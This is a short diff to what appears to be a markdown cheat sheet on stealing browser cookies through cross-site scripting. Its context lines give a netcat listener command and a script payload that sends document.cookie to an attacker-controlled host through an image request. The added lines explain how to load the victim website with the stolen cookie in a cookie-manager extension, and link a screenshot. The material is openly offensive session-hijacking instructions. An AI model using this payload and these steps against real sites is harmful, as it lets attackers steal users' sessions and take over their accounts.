@@ -13,3 +13,5 @@ To listen to remote connection from browser redirection
 No need to have a bogus.php page
 * `nc -nlvp 80`
 * `<script>new Image().src="http://Attacker_ip/bogus.php?output="+document.cookie;</script>`
+* Use Cookies Manager+ to open victim website with stolen cookie.
+![image](https://user-images.githubusercontent.com/55306768/70600573-9acfd900-1c22-11ea-8bcc-2ffd67f9290a.png)
